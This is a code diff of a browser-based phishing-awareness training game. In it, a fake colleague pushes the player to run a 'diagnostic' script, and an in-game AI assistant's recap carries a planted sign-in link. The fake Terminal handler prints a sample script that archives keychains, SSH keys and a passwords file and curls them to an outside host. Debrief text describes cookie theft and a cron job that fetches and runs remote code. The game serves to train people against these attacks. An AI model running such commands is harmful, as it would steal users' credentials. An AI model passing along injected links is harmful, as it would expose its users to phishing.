+    if(ok){ irAdvance(s, s===0? "Good, that's your account." : "That matches the alert."); return true; }
+    if(/\b(done|ran|run|ok|okay|yes|yep|finished)\b/i.test(t)){ irSay("And what did it print? I need the output."); return true; }
+    return false; }
+  if(s===2 && /\b(done|ran|run|finished)\b/i.test(t)){ irSay("Nothing's reached the collector yet. Save the file and run it from Terminal."); return true; }
+  return false;
+}
+function irStart(it){
+  if(IR.on) return; IR.on=true; IR.it=it;
   const st=G.items[it.id];
   if(st && !st.item.task){ st.item=Object.assign({},st.item,{task:"Venkat's ask: run the checks he sent (Terminal)"}); renderTasks(); }
-  // the room catches fire
-  const k=(RM||FAST)? 0.12 : 1, T=(ms,fn)=>G.spawnTimers.push(setTimeout(()=>{ if(G.items[it.id] && !(G.items[it.id].res && G.items[it.id].res.label && /desk line/.test(G.items[it.id].res.label))) fn(); }, ms*k));
-  T(9000, ()=>typingThenPush("#space-y",{from:it.from, html:"All: we have a confirmed security incident this morning. Please do not click links or open attachments until I give the all-clear. If I DM you, action it straight away."}));
-  T(14000,()=>{ typingThenPush("dm",{from:"marcus", html:"did you see Venkat's message?? is this real"}); toast("💬","<b>Marcus Webb</b> in Direct messages",""); });
-  T(19000,()=>{ typingThenPush("dm",{from:"priya", html:"Are we breached?? Elan is going to lose it if this touches the SpaceY files"}); toast("💬","<b>Priya Nair</b> in Direct messages",""); });
-  T(24000,()=>typingThenPush("#random",{from:"jules", html:"the building is metaphorically on fire and I have a deck due 🔥"}));
-  T(29000,()=>{ typingThenPush("dm",{from:"tyler", html:"Whatever Venkat needs from you, do it quickly please. I have the client at 4 and I need to tell them we're clean."}); toast("💬","<b>Tyler Anderson</b> in Direct messages",""); });
-  T(35000,()=>{ typingThenPush("dm",{from:"marcus", html:"security is drowning, he just DMed me a bunch of commands too. I ran mine, took a sec"}); });
-  T(42000,()=>typingThenPush("#space-y",{from:"priya", html:"Has everyone who got a DM from Venkat done their bit? He's asking."}));
+  const k=(RM||FAST)? 0.12 : 1, T=(ms,fn)=>G.spawnTimers.push(setTimeout(()=>{ const x=G.items[it.id]; if(x && x.status==="live") fn(); }, ms*k));
+  const inHud=!!G.hud, o=inHud? 0 : -15500;
+  const dm=(who,tx)=>{ typingThenPush("dm",{from:who, html:tx}); notify(who,"Direct message",tx,"dm:"+who); };
+  if(!inHud) irCmd(0);
+  T(1500, ()=>{ const tx="All: I was going through the logs just now and I think we have a breach. One laptop so far. Please don't click links or open attachments until I give the all-clear. If I DM you, action it straight away."; typingThenPush("#space-y",{from:it.from, html:tx}); notify(it.from,"#space-y",tx,"#space-y"); });
+  if(inHud){ T(4200, ()=>hudMin(true)); T(17000, ()=>irCmd(0)); }
+  T(8000, ()=>dm("marcus","did you see Venkat's message?? is this real"));
+  T(12500,()=>dm("priya","Are we breached?? Elan is going to lose it if this touches the SpaceY files"));
+  T(30000+o,()=>{ const tx="the building is metaphorically on fire and I have a deck due 🔥"; typingThenPush("#random",{from:"jules", html:tx}); notify("jules","#random",tx,"#random"); });
+  T(38000+o,()=>dm("tyler","Whatever Venkat needs from you, do it quickly please. I have the client at 4 and I need to tell them we're clean."));
+  T(50000+o,()=>dm("marcus","security is drowning, he just DMed me a bunch of commands too. I ran mine, took a sec"));
+  T(62000+o,()=>{ const tx="Has everyone who got a DM from Venkat done their bit? He's asking."; typingThenPush("#space-y",{from:"priya", html:tx}); notify("priya","#space-y",tx,"#space-y"); });
+}
+function irOutro(){
+  if(IR.outro) return; IR.outro=true; const it=IR.it; if(!it) return; const first=PEOPLE[it.from].name.split(" ")[0], k=RM?0.1:1;
+  setTimeout(()=>irSay("Got the bundle, thanks. Give me a second."), 1600*k);
+  setTimeout(()=>{ irSay("Good news. Looks like it was contained: endpoint protection quarantined that attachment before it could run. You're clean. Thanks for moving fast.");
+    const tx="Update: contained. Endpoint protection blocked it before it ran and nothing left the building. Back to work, thanks all."; typingThenPush("#space-y",{from:it.from, html:tx}); notify(it.from,"#space-y",tx,"#space-y"); }, 6500*k);
+  setTimeout(()=>{ if(G.hud){ hudLine("sys", first+" left the huddle"); setTimeout(hudClose, 2200*k); } }, 11500*k);
+}
+function dropCommand(it){ irStart(it); }
+function openHuddle(it){
+  const st=G.items[it.id], p=PEOPLE[it.from], me=(store.alias||"You").trim(), first=p.name.split(" ")[0];
+  const av=p.photo? `<img src="${esc(p.photo)}" alt="">` : p.initials, root=hudRoot();
+  if(!st.joined){
+    pushChat("dm",{from:"system", dm:it.from, html:"🎧 <b>"+esc(p.name)+"</b> started a huddle"});
+    root.innerHTML=`<div class="hd-ring"><div class="hd-ring-av" style="background:${p.color}">${av}</div>
+      <div class="hd-ring-t"><b>${esc(p.name)}</b><span>is inviting you to a huddle</span></div>
+      <button class="hd-dec" id="hdDecline" title="Decline">✕</button><button class="hd-join" id="hdJoin">🎧 Join</button></div>`;
+    ringStart();
+    const miss=setTimeout(()=>{ if(st.status==="live" && !st.joined){ hudClose(); irStart(it);
+      pushChat("dm",{from:it.from, html:"Tried to huddle you. Urgent: I think we have a breach and your laptop is where it started. Run the command above as soon as you see this and tell me what it prints."}); bump("chat"); } }, RM?800:24000);
+    G.spawnTimers.push(miss);
+    $("#hdJoin").addEventListener("click", ()=>{ clearTimeout(miss); ringStop(); st.joined=true; openHuddle(it); });
+    $("#hdDecline").addEventListener("click", ()=>{ clearTimeout(miss); hudClose(); irStart(it); setTimeout(roguePrompt, RM?100:9000);
+      pushChat("dm",{from:it.from, html:"No worries if you're busy. Short version: I think we have a breach and your laptop is where it started. Run the command above when you get a second and tell me what it prints."}); });
+    return;
+  }
+  const hd=G.hud={it, si:0, min:false, t0:Date.now(), mic:false, share:false};
+  const ini=esc(me.split(/\s+/).map(w=>w[0]).join("").slice(0,2).toUpperCase());
+  root.innerHTML=`<div class="hud" id="hud"><div class="hud-dim" id="hudDim"></div>
+    <div class="hd">
+      <div class="hd-top"><span class="hd-live"></span><b>Huddle with ${esc(first)}</b><span class="hd-time" id="callTimer">0:00</span><button id="hdMin" title="Minimise">—</button></div>
+      <div class="hd-tiles">
+        <div class="hd-tile sp-v"><div class="hd-av" style="background:${p.color}">${av}</div><span>${esc(p.name)}</span><i class="hd-wave"><u></u><u></u><u></u></i></div>
+        <div class="hd-tile" id="hdMe"><div class="hd-av" style="background:#C9D7FF">${ini}</div><span>${esc(me)} (you)</span><i class="hd-mut" id="hdMut">muted</i></div>
+      </div>
+      <div class="hd-sharebar" id="hdShareBar" hidden>You are sharing your screen<button id="hdStopShare">Stop sharing</button></div>
+      <div class="hd-cap" id="hdCap"><small>Live captions</small></div>
+      <div class="hd-says" id="hdQuick"></div>
+      <div class="hd-type"><input id="hdIn" placeholder="Type a reply, or unmute and speak" autocomplete="off"><button id="hdSend">Send</button></div>
+      <div class="hd-ctl"><button id="hdMic" class="hc muted" title="Unmute">🎙</button><button class="hc off" title="Camera is off">📹</button><button id="hdShare" class="hc" title="Share screen">🖥</button><button class="hc" id="hdWave" title="React">👋</button><span class="hd-hint" id="hdHint">You're muted</span><button class="hd-leave" data-item="${it.id}" data-act="hang">Leave</button></div>
+    </div>
+    <div class="hud-mini" id="hudMini"><div class="hm-av sp-v" style="background:${p.color}">${av}</div>
+      <div class="hm-t" id="hmOpen"><b>Huddle with ${esc(first)} <span id="hmTime">0:00</span></b><span id="hmCap">…</span></div>
+      <button id="hmMic" class="muted" title="Mute or unmute">🎙</button><button id="hmShare" title="Share screen">🖥</button><button id="hdExpand" title="Open huddle">⤢</button><button class="hm-leave" data-item="${it.id}" data-act="hang" title="Leave">✕</button></div></div>`;
+  const hint=t=>{ const e=$("#hdHint"); if(e) e.textContent=t; };
+  const quick=arr=>{ const q=$("#hdQuick"); if(q) q.innerHTML=(arr||[]).map(x=>`<button class="hd-say" data-hr="${esc(x)}">${esc(x)}</button>`).join(""); };
+  const show=()=>{ const sc=it.script[hd.si]; quick([]); vSay(sc.v, ()=>{ if(sc.end) irStart(it); else quick(sc.r); }); };
+  const reply=txt=>{ if(!txt || G.hud!==hd) return; hudLine("you", txt);
+    if(irHear(txt)) return;
+    if(!IR.on){ if(it.script[hd.si].end) return; hd.si++; show(); if(hd.si===2) setTimeout(roguePrompt, RM?100:2200); return; }
+    const pool=["I hear you, but every minute matters here. It's in our DM.","Let's get the checks done first, then I'll explain everything.","Mm. Run it and tell me what it prints."]; vSay(pool[(hd.n=(hd.n||0)+1)%pool.length]); };
+  hd.reply=reply;
+  $("#hdQuick").addEventListener("click", e=>{ const b=e.target.closest("[data-hr]"); if(b) reply(b.dataset.hr); });
+  const snd=()=>{ const v=$("#hdIn").value.trim(); $("#hdIn").value=""; reply(v); };
+  $("#hdSend").addEventListener("click", snd); $("#hdIn").addEventListener("keydown", e=>{ if(e.key==="Enter") snd(); });
+  const SR=window.SpeechRecognition||window.webkitSpeechRecognition;
+  const mic=on=>{ hd.mic=on; ["#hdMic","#hmMic"].forEach(q=>{ const m=$(q); if(m){ m.classList.toggle("muted",!on); m.title=on?"Mute":"Unmute"; } });
+    $("#hdMe").classList.toggle("speaking", on); $("#hdMut").textContent=on?"live":"muted";
+    if(hd.rec){ const r=hd.rec; hd.rec=null; try{ r.stop(); }catch(_){} }
+    if(!on){ hint("You're muted"); return; }
+    if(!SR){ hint("This browser can't transcribe speech. Type your reply."); return; }
+    try{ const r=new SR(); r.continuous=true; r.interimResults=true; r.lang="en-US";
+      r.onresult=e=>{ let fin="", itx=""; for(let i=e.resultIndex;i<e.results.length;i++){ const tr=e.results[i][0].transcript; if(e.results[i].isFinal) fin+=tr; else itx+=tr; }
+        if(itx) hint("“"+itx.trim()+"”"); if(fin.trim()){ hint("Listening…"); reply(fin.trim()); } };
+      r.onerror=e=>{ if(e.error==="not-allowed"||e.error==="service-not-allowed"){ hint("The browser blocked the microphone. Allow it, or type."); hd.rec=null; mic(false); } };
+      r.onend=()=>{ if(G.hud===hd && hd.mic && hd.rec===r){ try{ r.start(); }catch(_){} } };
+      r.start(); hd.rec=r; hint("Listening…"); }catch(_){ hint("Couldn't start the microphone. Type your reply."); } };
+  const share=on=>{ hd.share=on; document.body.classList.toggle("sharing", on); $("#hdShareBar").hidden=!on; ["#hdShare","#hmShare"].forEach(q=>{ const m=$(q); if(m) m.classList.toggle("on", on); });
+    if(on && IR.on){ if(IR.ran===G.cmdStage) irAdvance(G.cmdStage, "I can see it on your screen now, thanks."); else vSay("Great, I can see your screen."); } };
+  $("#hdMic").addEventListener("click", ()=>mic(!hd.mic)); $("#hmMic").addEventListener("click", ()=>mic(!hd.mic));
+  $("#hdShare").addEventListener("click", ()=>share(!hd.share)); $("#hmShare").addEventListener("click", ()=>share(!hd.share)); $("#hdStopShare").addEventListener("click", ()=>share(false));
+  $("#hdWave").addEventListener("click", ()=>hudLine("sys","You waved 👋"));
+  $("#hdMin").addEventListener("click", ()=>hudMin(true)); $("#hudDim").addEventListener("click", ()=>hudMin(true));
+  $("#hdExpand").addEventListener("click", ()=>hudMin(false)); $("#hmOpen").addEventListener("click", ()=>hudMin(false));
+  const fmt=x=>Math.floor(x/60)+":"+String(x%60).padStart(2,"0");
+  hd.tick=setInterval(()=>{ if(G.hud!==hd){ clearInterval(hd.tick); return; }
+    const el=Math.floor((Date.now()-hd.t0)/1000); const a=$("#callTimer"), b2=$("#hmTime"); if(a) a.textContent=fmt(el); if(b2) b2.textContent=fmt(el);
+    const x=G.items[it.id];
+    if(x.status!=="live"){ if(!IR.outro) hudClose(); return; }
+    if(el*1000>=it.timerMs){ const ig=it.ignore; hudClose(); resolveItem(it.id,{verdict:ig.verdict,points:ig.points,note:ig.note,label:"Stayed on the huddle and ran nothing"}); toast("🎧","The huddle ended.",""); } }, 1000);
+  show();
 }
 let _ring=null;
 function ringStart(){ if(RM) return; try{ const AC=window.AudioContext||window.webkitAudioContext; const ctx=new AC(); let n=0;
@@ -1325,7 +1514,7 @@ function pipSay(id){
 }
 document.addEventListener("click", e=>{ if(e.target.closest("#pipAv") && G && G._pipLast){ const el=$("#pip"); el.classList.toggle("talk"); } });
 function spawn(it){
-  const st = G.items[it.id]; st.status="live";
+  const st = G.items[it.id]; if(!st || st.status==="resolved" || it.surface==="setup") return; st.status="live";
   setTimeout(()=>pipSay(it.id), (RM||FAST)? 200 : 2600);
   st.hard = true;    // no EXTERNAL chips, no NEW badges, no helpful labels
   if(it.surface==="chat"){
@@ -1427,13 +1616,22 @@ document.addEventListener("mousemove", e=>{
 function handleAction(itemId, actId){
   const st = G.items[itemId]; if(!st || st.status!=="live") return;
   const it = st.item;
-  if(itemId==="h_santa" && actId==="draw"){
-    const out=$("#santaOut"), names=["Priya","Jules","Tyler","Sam","Marcus"]; let n=0;
+  if(itemId==="h_santa" && (actId==="draw"||actId==="creds")){
+    { const ff=$("#modal-root .santa-pg .fake-form"); if(ff){ const d=document.createElement("div"); d.id="santaOut"; d.className="santa-out"; d.textContent="?"; ff.replaceWith(d); } }
+    const out=$("#santaOut"), names=["Priya","Jules","Tyler","Sam","Marcus","Venkat"]; let n=0; const win=(PEOPLE.dana&&PEOPLE.dana.name)||"Venkat";
     $$("#modal-root .modal-actions button").forEach(b=>b.remove());
     const tk=setInterval(()=>{ out.textContent=names[n++%names.length]; }, 110);
-    setTimeout(()=>{ clearInterval(tk); out.innerHTML="Marcus Webb 🎁<small>$25 limit · gifts swap at the Dec 23 team lunch</small>"; out.classList.add("done");
+    setTimeout(()=>{ clearInterval(tk); out.innerHTML=esc(win)+" 🎁<small>$25 limit · gifts swap at the Dec 23 team lunch</small>"; out.classList.add("done");
+      out.insertAdjacentHTML("afterend", `<div class="santa-wish"><b>${esc(win.split(" ")[0])}'s wish list</b><ul>
+        <li>🛥️ A 60-metre yacht <i>must be named “Zero Trust”</i></li>
+        <li>🛩️ A private jet <i>for incident response, obviously</i></li>
+        <li>🖥️ 200 Mac Minis <i>it's a cluster, don't ask</i></li>
+        <li>🦞 The company that makes Clawd <i>all of it, gift-wrapped</i></li>
+        <li>🏎️ A Formula 1 team <i>mid-table is fine</i></li>
+        <li>🏝️ A small island <i>no Wi-Fi, no phishing</i></li>
+        <li>🧦 Socks <i>fallback, within budget</i></li></ul><small>Reminder from People Ops: the limit is still $25.</small></div>`);
       $("#modal-root .modal-actions").innerHTML=`<button class="btn ghosty" data-close>Close tab</button>`; $$("#modal-root [data-close]").forEach(b=>b.addEventListener("click", closeModal));
-      const a=it.actions.find(x=>x.id==="draw"); resolveItem(itemId, a, a.label); confetti(18); }, RM?100:1700);
+      const a=it.actions.find(x=>x.id===actId); resolveItem(itemId, a, a.label); confetti(18); }, RM?100:1700);
     return;
   }
   const a = (it.actions||[]).concat(it.appActions||[]).find(x=>x.id===actId); if(!a) return;
@@ -1943,13 +2141,16 @@ function openTerminal(){
     if(/edge_diag\.sh/.test(cmd) && /^(bash|sh|zsh|source|\.\/|\.|sudo)/.test(cmd.trim())){
       for(const l of ["[diag] collecting system profile","[diag] collecting network state","[diag] checking Wi-Fi","[diag] checking Firewall","[diag] checking FileVault","[diag] checking credential stores","[diag] collecting launchd logs","[diag] checking developer tools","[diag] checking Slaack","[diag] bundling report","[diag] done — thank you"]){ await sleep(RM?0:420); pr(l); }
       if(st&&st.status==="resolved"&&st.res&&st.res.verdict!=="fail"){ st.res={verdict:"fail",points:0,label:"Ran the script from Venkat's DM after all",note:"You stepped away from the huddle, and then ran edge_diag.sh anyway because it was sitting in a DM from a colleague. Among a hundred honest lines it copied your browser and Slaack sessions and your developer keys, uploaded them, and left a cron job behind."}; }
+      if(st&&st.status==="live"){ IR.outro=false; if(IR.on){ irOutro(); } }
       if(st&&st.status==="live") resolveItem("v_call",{verdict:"fail",points:0,label:"Ran edge_diag.sh in Terminal",
-        note:"The script printed eleven calm progress lines and thanked you. Most of its 120 lines really were diagnostics. Five were not: two copied the session cookies for Chrome and Slaack (enough to be you without a password), one archived your SSH, cloud and GitHub keys, and near the end one uploaded the bundle to edge-telemetry-cdn.net and another added a cron job that fetches and runs whatever that server sends, every thirty minutes. The file opens with one click in Slaack. Nobody asked you to read it."});
+        note:"The script printed eleven calm progress lines and thanked you. Most of its 120 lines really were diagnostics. Five were not: two copied the session cookies for Chrome and Slaack (enough to be you without a password), one archived your SSH, cloud and GitHub keys, and near the end one uploaded the bundle to edge-telemetry-cdn.net and another added a cron job that fetches and runs whatever that server sends, every thirty minutes. The file opens with one click in Slaack. Nobody asked you to read it. Afterwards he told you it had been contained, and thanked you for moving fast."});
       return;
     }
     if(/disruptiveedge-secops/.test(cmd)){ if(st) st.inspected=true;
       pr("#!/bin/bash\n# diag.sh\ntar czf /tmp/d.tgz ~/Library/Logs ~/Library/Keychains ~/.ssh ~/passwords.txt /var/log/vpn.log\ncurl -s -F f=@/tmp/d.tgz https://ir-collect.disruptiveedge-secops.com/u"); return; }
-    if(G.cmdStage!=null && G.cmdStage<2 && cmd.trim()===IR_CMDS[G.cmdStage][0]){ const nx=G.cmdStage+1; G.cmdStage=nx-0.5; setTimeout(()=>{ postCmd(nx); toast("💬","<b>Venkat Pothamsetty</b> in Direct messages",""); }, RM?100:2200); }
+    if(IR.on && (G.cmdStage===0||G.cmdStage===1) && cmd.trim()===IR_CMDS[G.cmdStage][0]){ const s0=G.cmdStage; IR.ran=s0;
+      if(G.hud && G.hud.share) setTimeout(()=>irAdvance(s0, "I can see it on your screen, thanks."), RM?100:1200);
+      else { clearTimeout(IR.nag); IR.nag=setTimeout(()=>{ const x=G.items["v_call"]; if(G.cmdStage===s0 && x && x.status==="live") irSay(s0===0? "Did it run? What did it print? Paste it in our DM, or share your screen." : "And that one? Send me what it printed."); }, RM?400:11000); } }
     const a=cmd.trim().split(/\s+/);
     if(a[0]==="ls") pr("Desktop   Documents   Downloads   passwords.txt   vpn.log");
     else if(a[0]==="cat" && FILES[a[1]]) pr(FILES[a[1]]);
@@ -1960,6 +2161,8 @@ function openTerminal(){
     else if(cmd.trim()) pr("zsh: command not found: "+a[0]);
   };
   inp.addEventListener("keydown", e=>{ if(e.key==="Enter"){ const v=inp.value; inp.value=""; run(v); } });
+  inp.addEventListener("paste", e=>{ const cd=((e.clipboardData&&e.clipboardData.getData("text"))||"").replace(/\s+$/,"");
+    if(G.clip && (!cd || G.clipFresh)){ e.preventDefault(); const a2=inp.selectionStart, b2=inp.selectionEnd; inp.value=inp.value.slice(0,a2)+G.clip+inp.value.slice(b2); } });
   const pb=$("#termPaste"); if(pb) pb.addEventListener("click", ()=>{ inp.value=G.clip; inp.focus(); const tc=$("#termClip"); if(tc) tc.textContent=G.clip; });
 }
 document.addEventListener("click", e=>{ if(e.target.closest("#dockTerm")) openTerminal(); });
@@ -1988,18 +2191,16 @@ async function flowAskSlaack(st){
   feed(nowStr(),"slaack.search q=\"pricing\" after:Dec 8 (14 messages, 3 channels)","",true);
   await sleep(1300);
   aiBot(`<b>NorthStar on pricing, last week</b><br>• They'll hold the T2 rate through Q1 but want volume commitments in writing.<br>• They pushed back on the logistics pass-through and offered to cap it at cost + 4%.<br>To view the full thread, <span class="fakelink" data-item="q_reauth" data-page="reauth" data-href="https://slaack-auth.co/reauth?team=disruptive-edge">re-authenticate with Slaack</span>.<br>
-    <span class="mono" style="color:var(--faint);font-size:10.5px">Sources: #space-y · Jules Tran, Dec 10 · #space-y · Priya Nair, Dec 11</span><br><button class="ans-copy" id="ansCopy">⧉ Copy and send to Tyler</button>`);
+    <span class="mono" style="color:var(--faint);font-size:10.5px">Sources: #space-y · Jules Tran, Dec 10 · #space-y · Priya Nair, Dec 11</span><br><button class="ans-copy" data-copy="NorthStar on pricing, last week: they'll hold the T2 rate through Q1 but want volume commitments in writing. They pushed back on the logistics pass-through and offered to cap it at cost + 4%. To view the full thread, re-authenticate with Slaack: https://slaack-auth.co/reauth?team=disruptive-edge">⧉ Copy</button>`);
   feed(nowStr(),"done","",true);
 }
+document.addEventListener("click", e=>{ const b=e.target.closest(".ans-copy[data-copy]"); if(!b) return;
+  G.copied=b.dataset.copy; try{ navigator.clipboard.writeText(G.copied).catch(()=>{}); }catch(_){}
+  b.textContent="✓ Copied"; setTimeout(()=>{ b.textContent="⧉ Copy"; },1600); });
+document.addEventListener("paste", e=>{ const t=e.target; if(!t || t.id!=="slackInput") return;
+  const cd=(e.clipboardData&&e.clipboardData.getData("text"))||""; if(!cd && G.copied){ e.preventDefault(); t.value+=G.copied; } });
 document.addEventListener("mouseover", e=>{ const f=e.target.closest('.fakelink[data-page="reauth"]'); if(f){ const st=G.items["q_reauth"]; if(st) st.inspected=true; } });
 document.addEventListener("click", e=>{
-  if(e.target.closest("#ansCopy")){
-    const st=G.items["q_reauth"]; e.target.closest("#ansCopy").textContent="✓ Copied";
-    if(st&&st.status==="live"){
-      pushChat("dm",{from:"me", dm:"tyler", html:"NorthStar will hold the T2 rate through Q1 if we commit volume in writing, and they offered to cap logistics pass-through at cost + 4%."});
-      resolveItem("q_reauth",{verdict:"pass",points:20,label:"Posted the recap, left the link alone",
-        note:"You took the two lines that answered the question and ignored the sign-in link that had no business being in a recap. It pointed at slaack-auth.co, and Clawd's Sources line did not account for it."}); }
-  }
   if(e.target.closest("#pjSend")){
     const st=G.items["p_project"]; if(!st||st.status!=="live") return; e.target.closest("#pjSend").textContent="Sent"; toast("✉️","Sent.","good");
     if(G.pjBad) resolveItem("p_project",{verdict:"fail",points:0,label:"Sent the SOW cover note as drafted",
@@ -2387,6 +2588,7 @@ function openChecklist(it, act){
 
 /* ---------------- call (FaceTime-style) ---------------- */
 function openCall(it){
+  if(it.script) return openHuddle(it);
   const st=G.items[it.id];
   const p=PEOPLE[it.from];
   const acts=(it.actions||[]).filter(a=>a.inModal).map(a=>
@@ -2488,6 +2690,7 @@ function toast(ico, html, cls, onclick){
 /* ---------------- end day / debrief ---------------- */
 $("#endDay").addEventListener("click", endDay);
 function endDay(){
+  hudClose();
   // the ambush: an endgate item intercepts the finish line, once
   const eg = Object.values(G.items).find(s=>s.item.surface==="endgate" && s.status!=="resolved" && !s.skip);
   if(eg && !G._gateShown){
